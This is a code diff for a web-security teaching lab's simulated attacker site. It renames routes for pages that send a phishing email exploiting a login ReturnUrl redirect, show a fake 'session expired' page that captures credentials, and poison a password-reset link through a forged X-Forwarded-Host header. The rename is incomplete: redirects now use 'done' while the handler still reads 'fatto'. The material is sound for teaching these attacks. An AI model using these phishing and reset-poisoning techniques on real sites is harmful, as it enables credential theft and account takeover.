@@ -8,8 +8,8 @@ namespace Rampart.Web.Chapters.Ch15.Attacker;
 // Le pagine del truffatore per le prove a mano del capitolo 15. Le serve lo stesso Rampart, sulla
 // porta subito dopo la sua (5002 accanto alla 5001, come il sito del truffatore del capitolo 4):
 // per il browser è un altro sito. Fanno quello che un truffatore fa con i suoi strumenti:
-//   /pannello            manda l'email trappola (15.1) e chiede il reset con l'Host falso (15.2);
-//   /sessione-scaduta    la pagina dove arriva la vittima del 15.1, che imita Rampart;
+//   /panel            manda l'email trappola (15.1) e chiede il reset con l'Host falso (15.2);
+//   /session-expired    la pagina dove arriva la vittima del 15.1, che imita Rampart;
 //   /reset-password      la pagina dove arriva il link avvelenato del 15.2.
 public static class AttackerPages
 {
@@ -22,22 +22,22 @@ public static class AttackerPages
     {
         var site = app.MapGroup("").RequireHost(Hosts).AllowAnonymous().DisableAntiforgery();
 
-        site.MapGet("/pannello", (string? fatto) => Html(Panel(fatto)));
+        site.MapGet("/panel", (string? fatto) => Html(Panel(fatto)));
 
-        // 15.1 L'email trappola a Ottica Lumen: un link al login VERO di Rampart, con ReturnUrl qui.
-        site.MapPost("/pannello/email", async (HttpContext http, IEmailSender mail) =>
+        // 15.1 L'email trappola a Lumen Optics: un link al login VERO di Rampart, con ReturnUrl qui.
+        site.MapPost("/panel/email", async (HttpContext http, IEmailSender mail) =>
         {
-            string link = $"{RampartUrl(http)}/login?returnUrl={Uri.EscapeDataString($"https://{http.Request.Host}/sessione-scaduta")}";
-            await mail.SendAsync("ordini@otticalumen.example", "La tua fattura di ottobre è pronta",
-                "Gentile cliente,\n\nla fattura di ottobre è disponibile nel portale di Carta & Co.\n" +
-                $"Accedi per vederla:\n{link}\n\nCordiali saluti,\nAmministrazione Carta & Co.");
-            return Results.Redirect("/pannello?fatto=email");
+            string link = $"{RampartUrl(http)}/login?returnUrl={Uri.EscapeDataString($"https://{http.Request.Host}/session-expired")}";
+            await mail.SendAsync("orders@lumenoptics.example", "La tua fattura di ottobre è pronta",
+                "Gentile cliente,\n\nla fattura di ottobre è disponibile nel portale di Paper & Co.\n" +
+                $"Accedi per vederla:\n{link}\n\nCordiali saluti,\nAmministrazione Paper & Co.");
+            return Results.Redirect("/panel?done=email");
         });
 
         // 15.2 La richiesta di reset per la vittima, con il nome host falsificato. Il truffatore la
         // manda con un suo strumento: qui lo fa il server di questa pagina. Il cookie della prova del
         // Laboratorio viaggia con la richiesta, così risponde la versione del codice scelta.
-        site.MapPost("/pannello/reset", async ([FromForm] string? username, HttpContext http, IHttpClientFactory clients) =>
+        site.MapPost("/panel/reset", async ([FromForm] string? username, HttpContext http, IHttpClientFactory clients) =>
         {
             var request = new HttpRequestMessage(HttpMethod.Post, $"{RampartUrl(http)}/forgot-password")
             {
@@ -48,11 +48,11 @@ public static class AttackerPages
             if (trial is not null)
                 request.Headers.Add("Cookie", $"{ActiveTrial.CookieName}={trial}");
             using var response = await clients.CreateClient(HttpClientName).SendAsync(request);
-            return Results.Redirect($"/pannello?fatto=reset-{(int)response.StatusCode}");
+            return Results.Redirect($"/panel?done=reset-{(int)response.StatusCode}");
         });
 
-        site.MapGet("/sessione-scaduta", () => Html(ExpiredSession(null)));
-        site.MapPost("/sessione-scaduta", ([FromForm] string? username, [FromForm] string? password) =>
+        site.MapGet("/session-expired", () => Html(ExpiredSession(null)));
+        site.MapPost("/session-expired", ([FromForm] string? username, [FromForm] string? password) =>
             Html(ExpiredSession((username ?? "", password ?? ""))));
 
         site.MapGet("/reset-password", (string? token) => Html(StolenToken(token ?? "")));
@@ -89,19 +89,19 @@ public static class AttackerPages
     private static string Panel(string? done) => Page("Pannello del truffatore", $$"""
         <div class="wrap">
           <h1>Pannello del truffatore</h1>
-          {{(done == "email" ? "<p class=\"loot\">Email trappola inviata a Ottica Lumen. Ora fai la vittima: apri la Posta finta di Rampart.</p>" : "")}}
+          {{(done == "email" ? "<p class=\"loot\">Email trappola inviata a Lumen Optics. Ora fai la vittima: apri la Posta finta di Rampart.</p>" : "")}}
           {{(done?.StartsWith("reset-") == true ? "<p class=\"loot\">Richiesta di reset mandata a Rampart con il nome host di questo sito. Ora fai la vittima: apri la Posta finta di Rampart.</p>" : "")}}
           <div class="card">
             <h2>Caso 15.1 · Email trappola</h2>
-            <p>Manda a Ottica Lumen un'email che sembra di Carta &amp; Co. Il link porta al login vero di
+            <p>Manda a Lumen Optics un'email che sembra di Paper &amp; Co. Il link porta al login vero di
             Rampart, ma dopo l'accesso rimanda qui.</p>
-            <form method="post" action="/pannello/email"><button>Manda l'email trappola</button></form>
+            <form method="post" action="/panel/email"><button>Manda l'email trappola</button></form>
           </div>
           <div class="card">
             <h2>Caso 15.2 · Reset con l'Host falsificato</h2>
             <p>Chiede a Rampart il reset della password della vittima, dichiarando come nome del sito
             questo indirizzo (intestazione <code>X-Forwarded-Host</code>).</p>
-            <form method="post" action="/pannello/reset">
+            <form method="post" action="/panel/reset">
               <label for="username">Nome utente della vittima</label>
               <input id="username" name="username" value="anna">
               <button>Chiedi il reset per la vittima</button>
@@ -115,9 +115,9 @@ public static class AttackerPages
             ? """
               <div class="login">
                 <h2 style="margin:0 0 4px">Rampart</h2>
-                <p style="color:#64748B;margin:0 0 20px">Gestionale dimostrativo di Carta &amp; Co.</p>
+                <p style="color:#64748B;margin:0 0 20px">Gestionale dimostrativo di Paper &amp; Co.</p>
                 <p style="background:#FEF3C7;border-radius:6px;padding:10px 12px;font-size:14px">La sessione è scaduta. Per sicurezza, inserisci di nuovo le tue credenziali.</p>
-                <form method="post" action="/sessione-scaduta">
+                <form method="post" action="/session-expired">
                   <label for="username">Nome utente</label><input id="username" name="username">
                   <label for="password">Password</label><input id="password" name="password" type="password">
                   <button style="width:100%">Accedi</button>
